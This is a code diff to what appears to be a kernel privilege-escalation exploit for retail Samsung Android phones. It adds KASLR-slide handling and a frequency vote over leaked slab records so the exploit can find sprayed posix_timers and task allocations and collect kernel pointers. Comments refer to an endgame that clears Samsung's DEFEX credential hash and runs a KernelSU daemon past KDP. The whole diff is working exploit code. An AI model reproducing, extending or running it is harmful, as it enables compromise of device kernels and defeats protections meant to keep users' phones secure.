@@ -753,6 +753,30 @@ static int g_timer_go_r = -1, g_timer_go_w = -1;
 static int g_cpu = CPU_TRIG;
 static unsigned long long g_base;
 static unsigned long long g_slide;
+
+/*
+ * A runtime call site is its static address plus the KASLR slide. Slides are
+ * page-aligned but not always 2MB-aligned: retail Samsung kernels here slide
+ * by 0xA0000, which changes the low 21 bits and made the old equality filter
+ * reject the real posix_timers site (512 allocations, wrong low21). Accept a
+ * page-aligned delta in a sane window and let callers vote by frequency;
+ * the calibration mass-produces timers from one site, so it dominates.
+ */
+static int slide_window_ok(unsigned long long site,
+                           unsigned long long static_site)
+{
+    long long delta = (long long)(site - static_site);
+
+    if ((site & 0xfffULL) != (static_site & 0xfffULL))
+        return 0;
+    return delta >= -(256LL << 20) && delta <= (256LL << 20);
+}
+
+/* Runtime low-21 of a static address shifted by the derived slide (mod 2^21). */
+static unsigned long long slide_adjusted_low21(unsigned long long static_low21)
+{
+    return (static_low21 + (g_slide & 0x1fffffULL)) & 0x1fffffULL;
+}
 static int g_held;
 static int g_fake_stage;
 /* Samsung endgame: DEFEX creds_hash clear + KDP-safe ksud exec. */
@@ -1264,7 +1288,7 @@ static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
             }
             continue;
         }
-        if ((u64(b, i) & 0x1fffffULL) != TIMER_SITE_LOW21 ||
+        if ((u64(b, i) & 0x1fffffULL) != slide_adjusted_low21(TIMER_SITE_LOW21) ||
             u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
             u64(b, i + ALLOC_REQ_OFF + 8) != TIMER_ALLOC)
             continue;
@@ -1293,6 +1317,53 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
                              unsigned long long *out, int max,
                              unsigned long long *first_site)
 {
+    enum { MAXK = 64 };
+    unsigned long long key[MAXK];
+    int cntk[MAXK];
+    int nk = 0;
+
+    /* Pass 1: vote among slide-window candidates (see slide_window_ok). */
+    for (size_t i = 8; i + 40 <= n; i += 4)
+    {
+        unsigned long long site, ptr;
+        int k;
+
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        site = u64(b, i);
+        if (!slide_window_ok(site, STATIC_TIMER_SITE))
+            continue;
+        ptr = u64(b, i + 8);
+        if (u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
+            u64(b, i + ALLOC_REQ_OFF + 8) != TIMER_ALLOC ||
+            !is_kernel_ptr(ptr))
+            continue;
+        for (k = 0; k < nk; k++)
+            if (key[k] == site)
+                break;
+        if (k == nk && nk < MAXK)
+        {
+            key[nk] = site;
+            cntk[nk] = 0;
+            nk++;
+        }
+        if (k < nk)
+            cntk[k]++;
+    }
+    if (!nk)
+        return 0;
+
+    int best = 0;
+
+    for (int k = 1; k < nk; k++)
+        if (cntk[k] > cntk[best])
+            best = k;
+    unsigned long long chosen = key[best];
+
+    if (first_site)
+        *first_site = chosen;
+
+    /* Pass 2: collect pointers from the winning site only. */
     int cnt = 0;
 
     for (size_t i = 8; i + 40 <= n; i += 4)
@@ -1302,15 +1373,13 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != TIMER_SITE_LOW21)
+        if (site != chosen)
             continue;
         ptr = u64(b, i + 8);
         if (u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
             u64(b, i + ALLOC_REQ_OFF + 8) != TIMER_ALLOC ||
             !is_kernel_ptr(ptr))
             continue;
-        if (!cnt && first_site)
-            *first_site = site;
         if (cnt < max)
             out[cnt++] = ptr;
     }
@@ -1445,7 +1514,7 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != COPY_PROCESS_LOW21)
+        if ((site & 0x1fffffULL) != slide_adjusted_low21(COPY_PROCESS_LOW21))
             continue;
         ptr = u64(b, i + 8);
         req = u64(b, i + ALLOC_REQ_OFF);
